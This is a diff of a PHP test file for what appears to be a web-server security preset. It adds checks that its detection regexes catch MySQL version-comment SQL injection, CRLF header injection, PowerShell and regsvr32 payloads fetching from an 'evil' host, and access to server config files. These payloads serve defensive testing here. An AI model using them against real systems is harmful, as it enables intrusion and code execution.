@@ -294,6 +294,12 @@ if (class_exists('SecpresetAPI')) {
 		&& preg_match($sqlRe, 'extractvalue/**/(1,x)') === 1
 		&& preg_match($sqlRe, 'updatexml/**/(1,x,y)') === 1
 		&& preg_match($sqlRe, 'hello world') === 0);
+	preset_check('SQL 注入正则覆盖 MySQL 版本注释绕过',
+		is_string($sql)
+		&& preg_match($sqlRe, '1 /*!50000union*/ /*!50000select*/ 1') === 1
+		&& preg_match($sqlRe, '/*!50000or*/ 1=1') === 1
+		&& preg_match($sqlRe, '/*!50000sleep*/ (5)') === 1
+		&& preg_match($sqlRe, 'hello world') === 0);
 	$exploit = $api->exploitPattern();
 	preset_check('漏洞利用载荷正则覆盖 JNDI/混淆/封装器/命令注入/LFI 且 XML 安全',
 		is_string($exploit)
@@ -476,6 +482,14 @@ if (class_exists('SecpresetAPI')) {
 		&& preg_match($exploitRe, 'regsvr32 /s /u http://evil/a.dll') === 1
 		&& preg_match($exploitRe, 'wmic process call create calc') === 1
 		&& preg_match($exploitRe, 'normal-value') === 0);
+	preset_check('漏洞利用正则扩展覆盖孤立 CR/LF 头注入与 PowerShell -c/-Command',
+		is_string($exploit)
+		&& preg_match($exploitRe, 'foo%0aSet-Cookie:x') === 1
+		&& preg_match($exploitRe, 'foo%0dLocation:http://evil') === 1
+		&& preg_match($exploitRe, 'foo%0aContent-Type:text/html') === 1
+		&& preg_match($exploitRe, 'powershell -nop -c iwr http://evil/a') === 1
+		&& preg_match($exploitRe, 'pwsh -Command Write-Host 1') === 1
+		&& preg_match($exploitRe, 'normal-value') === 0);
 	preset_check('防 CC 挑战页包含引擎占位符与 HTTP 头',
 		strpos($api->challengeHtml(), 'HTTP/1.1 200 OK') === 0
 		&& strpos($api->challengeHtml(), 'cbk_defender_') !== false);
@@ -579,6 +593,11 @@ if (class_exists('SecpresetAPI')) {
 		&& preg_match($ccPathRe, '/index.php.css') === 1
 		&& preg_match($ccPathRe, '/index.php%00.css') === 1
 		&& preg_match($ccPathRe, '/index.phtml.bak') === 1
+		&& preg_match($ccPathRe, '/static/app.css') === 0);
+	preset_check('防 CC PATH_INFO 补丁覆盖编码点号截断',
+		$ccPathRe !== ''
+		&& preg_match($ccPathRe, '/index.php%2e.css') === 1
+		&& preg_match($ccPathRe, '/index.phtml%2ebak') === 1
 		&& preg_match($ccPathRe, '/static/app.css') === 0);
 
 	$sqlChain = isset($chains['secpreset_sql_v1']) ? $chains['secpreset_sql_v1'] : null;
@@ -865,6 +884,12 @@ if (class_exists('SecpresetAPI')) {
 		&& preg_match($exposeRe, '/php_errorlog') === 1
 		&& preg_match($exposeRe, '/debug.log') === 1
 		&& preg_match($exposeRe, '/normal/log') === 0);
+	preset_check('暴露拦截扩展 php.ini/nginx.conf/httpd.conf 服务配置',
+		$exposeRe !== ''
+		&& preg_match($exposeRe, '/php.ini') === 1
+		&& preg_match($exposeRe, '/nginx.conf') === 1
+		&& preg_match($exposeRe, '/httpd.conf') === 1
+		&& preg_match($exposeRe, '/normal/app.conf') === 0);
 	$exploitParamChain = isset($chains['secpreset_exploit_param_v1']) ? $chains['secpreset_exploit_param_v1'] : null;
 	$exploitNameChain = isset($chains['secpreset_exploit_name_v1']) ? $chains['secpreset_exploit_name_v1'] : null;
 	$exploitPathChain = isset($chains['secpreset_exploit_path_v1']) ? $chains['secpreset_exploit_path_v1'] : null;
@@ -1240,7 +1265,7 @@ if (class_exists('SecpresetAPI')) {
 	preset_check('未启用 SSL 端口时不写入 HTTP→HTTPS 强制跳转链',
 		!isset($GLOBALS['pf_state']['site1']['chains']['BEGIN']['secpreset_https_redirect_v1']));
 	preset_check('首次应用写入预设版本标记用于后续升级迁移',
-		isset($GLOBALS['pf_state']['site1']['chains']['!sec_preset_meta']['secpreset_version_v17']));
+		isset($GLOBALS['pf_state']['site1']['chains']['!sec_preset_meta']['secpreset_version_v18']));
 
 	$syncCalls = 0;
 	foreach ($GLOBALS['pf_apicalls'] as $a) {
@@ -1516,7 +1541,7 @@ if (class_exists('SecpresetAPI')) {
 	$GLOBALS['pf_apicalls'] = array();
 	$GLOBALS['pf_port'] = '';
 	$up1 = $api->applyToVhost('siteup', 'strict');
-	unset($GLOBALS['pf_state']['siteup']['chains']['!sec_preset_meta']['secpreset_version_v17']);
+	unset($GLOBALS['pf_state']['siteup']['chains']['!sec_preset_meta']['secpreset_version_v18']);
 	$GLOBALS['pf_state']['siteup|response']['chains']['BEGIN']['secpreset_resp_hardening_v1']['models'] = array(
 		'mark_remove_header#server' => array('attr' => 'Server', 'val' => '.*'),
 	);
@@ -1547,7 +1572,7 @@ if (class_exists('SecpresetAPI')) {
 		&& in_array('!sec_preset_deny:secpreset_path_guard_v1', $upEdits, true)
 		&& isset($upHard['mark_remove_header#aspnet'], $upHard['mark_remove_header#generator'])
 		&& strpos($upPath, '%2e%2e') !== false
-		&& isset($GLOBALS['pf_state']['siteup']['chains']['!sec_preset_meta']['secpreset_version_v17'])
+		&& isset($GLOBALS['pf_state']['siteup']['chains']['!sec_preset_meta']['secpreset_version_v18'])
 		&& $upSync === 1);
 	$GLOBALS['pf_calls'] = array();
 	$GLOBALS['pf_apicalls'] = array();
@@ -1660,6 +1685,11 @@ preset_check('安全页文案说明 socat/LOLBins/error_log 与 Front-End-Https 
 	&& strpos($tpl, 'mshta') !== false
 	&& strpos($tpl, 'Front-End-Https') !== false
 	&& strpos($tpl, 'error_log') !== false);
+preset_check('安全页文案说明版本注释 SQL/CRLF 头注入/PowerShell -c 与配置文件暴露',
+	strpos($tpl, 'nginx.conf') !== false
+	&& strpos($tpl, 'PowerShell -c') !== false
+	&& strpos($tpl, '%0a') !== false
+	&& strpos($tpl, '/*!50000') !== false);
 $vhostApi = (string) @file_get_contents($web . '/framework/api/vhost.api.php');
 preset_check('建站成功后按预设自动套用（失败不阻断建站）',
 	strpos($vhostApi, "'secpreset', 'applyForNewVhost'") !== false
